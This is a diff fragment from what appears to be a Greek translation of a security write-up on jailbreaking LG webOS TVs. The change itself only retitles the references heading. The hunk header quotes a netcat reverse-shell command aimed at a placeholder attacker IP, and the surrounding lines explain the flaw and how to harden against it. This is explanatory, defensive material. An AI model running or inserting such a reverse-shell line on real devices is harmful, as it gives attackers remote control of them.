@@ -71,7 +71,7 @@ cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER-IP> 23231 > /tmp/f
 - Αυτή η κατηγορία σφαλμάτων προκύπτει από την εμπιστοσύνη σε τιμές που προέρχονται από κατάσταση client χωρίς προνόμια (TIDs) και τη σύνδεσή τους με privileged signal handlers ή logic.<sup>[[1]](#references)</sup>
 - Ενισχύστε την ασφάλεια επιβάλλοντας credentials στο socket, επικυρώνοντας τις μορφές των μηνυμάτων και αποσυνδέοντας τις privileged λειτουργίες από externally supplied thread identifiers.
 
-## References
+## <span class="translation-source-anchor" id="references"></span>Πηγές
 
 - [1] [Jailbreak webOS για διασκέδαση (μόνο για διασκέδαση)](https://ut.buglloc.com/2025/01/webos-jailbreak/)
 - [2] [LG WebOS TV Path Traversal, Authentication Bypass και Full Device Takeover (SSD Disclosure)](https://ssd-disclosure.com/lg-webos-tv-path-traversal-authentication-bypass-and-full-device-takeover/)
